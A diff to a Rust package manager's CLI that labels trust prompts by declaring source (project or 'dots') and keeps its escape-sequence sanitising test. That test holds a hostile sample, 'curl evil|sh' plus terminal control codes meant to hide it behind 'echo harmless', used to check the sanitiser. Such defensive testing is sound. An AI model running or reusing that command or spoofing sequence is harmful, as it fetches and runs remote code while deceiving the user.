@@ -53,7 +53,7 @@ pub(crate) fn add_package(app: &UzeApplication, add: AddArgs, verbose: bool) -> 
             plugin: &plugin,
             marketplace: &marketplace,
             machine: add.machine,
-            authority: trust_authority(add.trust).as_ref(),
+            authority: trust_authority(add.trust, DeclaredBy::at(app, &cwd()?)?).as_ref(),
             name_authority: name_collision_authority(add.alias, add.replace).as_ref(),
             format: add.format,
             verbose,
@@ -185,7 +185,9 @@ pub(crate) fn install_package(app: &UzeApplication, install: PackageInstall<'_>)
             )
         })?
     };
-    let (title, scope) = if report.declared {
+    let (title, scope) = if report.dots.is_some() {
+        ("Added to dots", "this machine and this dots")
+    } else if report.declared {
         ("Added to project", "this machine and this project")
     } else {
         (
@@ -296,22 +298,69 @@ pub(crate) fn context_path(path: Option<PathBuf>) -> PathBuf {
     path.unwrap_or_else(|| PathBuf::from("."))
 }
 
+/// What an installed report is followed by: the executables its plugins
+/// lack here, and the extensions they bring.
+pub(crate) fn follow_up_on_installed(
+    app: &UzeApplication,
+    done: &uze_application::application::InstalledProject,
+) {
+    let placed: Vec<String> = done.plugins.iter().chain(&done.updated).cloned().collect();
+    print!(
+        "{}",
+        progress::for_terminal(&render_requirement_gaps_of(
+            app,
+            placed.iter().map(String::as_str)
+        ))
+    );
+    ask_about_extensions(app, &placed);
+}
+
+/// What names a plugin nobody typed: the file of the project here, or the
+/// one of a dots.
+#[derive(Clone, Copy)]
+pub(crate) enum DeclaredBy {
+    Project,
+    Dots,
+}
+
+impl DeclaredBy {
+    /// The one the root verbs act on in `directory`.
+    pub(crate) fn at(app: &UzeApplication, directory: &Path) -> Result<Self> {
+        Ok(match app.dots().here(directory)? {
+            Some(_) => Self::Dots,
+            None => Self::Project,
+        })
+    }
+
+    fn named(self) -> &'static str {
+        match self {
+            Self::Project => "this project",
+            Self::Dots => "this dots",
+        }
+    }
+}
+
 /// Chooses who answers a trust question.
 ///
 /// Without `--trust`, an interactive terminal prompts and anything else
 /// refuses to answer — a pipeline gets `TRUST_REQUIRED` rather than a silent
 /// yes.
-pub(crate) fn trust_authority(trusted: bool) -> Box<dyn uze_application::TrustAuthority> {
+pub(crate) fn trust_authority(
+    trusted: bool,
+    declared_by: DeclaredBy,
+) -> Box<dyn uze_application::TrustAuthority> {
     if trusted {
         return Box::new(uze_application::AlwaysTrust);
     }
     if prompt::interactive() {
-        return Box::new(PromptingAuthority);
+        return Box::new(PromptingAuthority { declared_by });
     }
     Box::new(uze_application::NoTrustAuthority)
 }
 
-pub(crate) struct PromptingAuthority;
+pub(crate) struct PromptingAuthority {
+    declared_by: DeclaredBy,
+}
 
 impl uze_application::TrustAuthority for PromptingAuthority {
     fn authorize(&self, request: &uze_application::TrustRequest) -> uze_application::TrustOutcome {
@@ -321,7 +370,7 @@ impl uze_application::TrustAuthority for PromptingAuthority {
             // asking a person to trust a package whose capabilities they
             // could not see. What is being decided and the decision belong
             // to one stream.
-            eprint!("{}", trust_evidence(request));
+            eprint!("{}", trust_evidence(request, self.declared_by));
             match prompt::confirm("Trust and install?", false) {
                 Some(true) => uze_application::TrustOutcome::Granted,
                 Some(false) => uze_application::TrustOutcome::Denied,
@@ -343,7 +392,10 @@ impl uze_application::TrustAuthority for PromptingAuthority {
 /// sequence in a command could otherwise erase the line that shows it and
 /// draw a harmless one in its place, and the person would approve what
 /// they were never shown.
-pub(crate) fn trust_evidence(request: &uze_application::TrustRequest) -> String {
+pub(crate) fn trust_evidence(
+    request: &uze_application::TrustRequest,
+    declared_by: DeclaredBy,
+) -> String {
     use uze_application::inert_line as inert;
 
     let mut text = format!(
@@ -362,7 +414,8 @@ pub(crate) fn trust_evidence(request: &uze_application::TrustRequest) -> String 
         "runs commands on this machine"
     });
     if request.origin == uze_application::SourceOrigin::Project {
-        summary.push_str(", declared by this project");
+        summary.push_str(", declared by ");
+        summary.push_str(declared_by.named());
     }
     text.push_str(&format!(
         "  {} {}\n\n",
@@ -524,7 +577,7 @@ mod tests {
             }],
             previously_trusted: false,
         };
-        let evidence = trust_evidence(&request);
+        let evidence = trust_evidence(&request, DeclaredBy::Project);
         assert!(
             !evidence.chars().any(|character| {
                 matches!(character, '\u{1b}' | '\r' | '\u{9b}' | '\u{202e}' | '\u{7}')
@@ -534,5 +587,6 @@ mod tests {
         assert!(evidence.contains("curl evil|sh\\u{1b}[2K\\u{d}\\u{202e}echo harmless\\u{a}next"));
         assert!(evidence.contains("hook"));
         assert!(evidence.contains("declared by this project"));
+        assert!(trust_evidence(&request, DeclaredBy::Dots).contains("declared by this dots"));
     }
 }
